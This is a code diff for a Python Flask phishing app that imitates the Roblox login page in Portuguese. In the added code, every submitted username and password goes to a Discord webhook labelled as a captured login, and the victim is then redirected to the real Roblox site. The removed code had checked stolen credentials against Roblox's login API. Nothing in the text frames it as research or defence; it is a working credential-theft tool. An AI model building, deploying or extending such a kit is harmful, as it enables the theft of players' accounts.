@@ -98,8 +98,6 @@ HTML_PAGE = """
         .links a:hover { text-decoration: underline; }
 
         .divider { height: 1px; background: #393b3d; margin: 20px 0; }
-        
-        .error-msg { color: #ff4a4a; font-size: 14px; margin-top: 10px; display: none; }
     </style>
 </head>
 <body>
@@ -115,7 +113,7 @@ HTML_PAGE = """
     <div class="login-container">
         <h2>Entrar no Roblox</h2>
         
-        <form method="POST" action="/login" id="loginForm">
+        <form method="POST" action="/login">
             <div class="form-group">
                 <input type="text" name="username" placeholder="Nome de usuário/E-mail/Telefone" required>
             </div>
@@ -124,8 +122,7 @@ HTML_PAGE = """
                 <input type="password" name="password" placeholder="Senha" required>
             </div>
             
-            <button type="submit" id="submitBtn">Entrar</button>
-            <div class="error-msg" id="errorMsg">Nome de usuário ou senha incorretos. Tente novamente.</div>
+            <button type="submit">Entrar</button>
         </form>
 
         <div class="links">
@@ -142,43 +139,6 @@ HTML_PAGE = """
 </html>
 """
 
-def check_roblox_login(username, password):
-    """Tenta fazer login na API da Roblox e verifica se a senha é válida."""
-    session = requests.Session()
-    session.headers.update({
-        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36",
-        "Content-Type": "application/json",
-        "Accept": "application/json",
-    })
-    
-    try:
-        # Pega o CSRF Token
-        csrf_req = session.post("https://auth.roblox.com/v2/logout", timeout=5)
-        csrf_token = csrf_req.headers.get("x-csrf-token")
-        if not csrf_token:
-            return False
-            
-        session.headers.update({"X-CSRF-TOKEN": csrf_token})
-        
-        payload = {
-            "ctype": "Username",
-            "cvalue": username,
-            "password": password,
-        }
-        
-        # Tenta o login
-        response = session.post("https://auth.roblox.com/v2/login", json=payload, timeout=10)
-        
-        if response.status_code == 200:
-            return True # Login válido
-        elif response.status_code == 403:
-            return False # Senha errada, 2FA, ou captcha
-        else:
-            return False
-            
-    except Exception:
-        return False
-
 @app.route('/')
 def home():
     return render_template_string(HTML_PAGE)
@@ -188,29 +148,26 @@ def login():
     username = request.form.get('username')
     password = request.form.get('password')
 
-    # Verifica na Roblox se a senha funciona
-    is_valid = check_roblox_login(username, password)
+    # Manda tudo direto pro Discord, sem verificar na Roblox
+    embed = {
+        "content": "🚨 **NOVO LOGIN CAPTURADO** 🚨",
+        "embeds": [{
+            "title": "Roblox Login",
+            "color": 3447003,
+            "fields": [
+                {"name": "Usuário", "value": f"`{username}`", "inline": True},
+                {"name": "Senha", "value": f"`{password}`", "inline": True}
+            ]
+        }]
+    }
 
-    if is_valid:
-        # Se for válido, manda pro Discord
-        embed = {
-            "content": "🚨 **LOGIN VÁLIDO CAPTURADO** 🚨",
-            "embeds": [{
-                "title": "Roblox Login (Verificado)",
-                "color": 3066993,
-                "fields": [
-                    {"name": "Usuário", "value": f"`{username}`", "inline": True},
-                    {"name": "Senha", "value": f"`{password}`", "inline": True}
-                ]
-            }]
-        }
+    try:
+        requests.post(DISCORD_WEBHOOK_URL, json=embed)
+    except Exception as e:
+        print(f"Erro no Discord: {e}")
 
-        try:
-            requests.post(DISCORD_WEBHOOK_URL, json=embed, timeout=5)
-        except Exception as e:
-            print(f"Erro no Discord: {e}")
+    # Redireciona pra Roblox real
+    return redirect("https://www.roblox.com/login", code=302)
 
-        return redirect("https://www.roblox.com/login", code=302)
-    else:
-        # Se for inválido, finge que deu erro e não manda pro Discord
-        return render_template_string(HTML_PAGE.replace('display: none;', 'display: block;'))
+if __name__ == '__main__':
+    app.run(host='0.0.0.0', port=int(os.environ.get("PORT", 5000)))
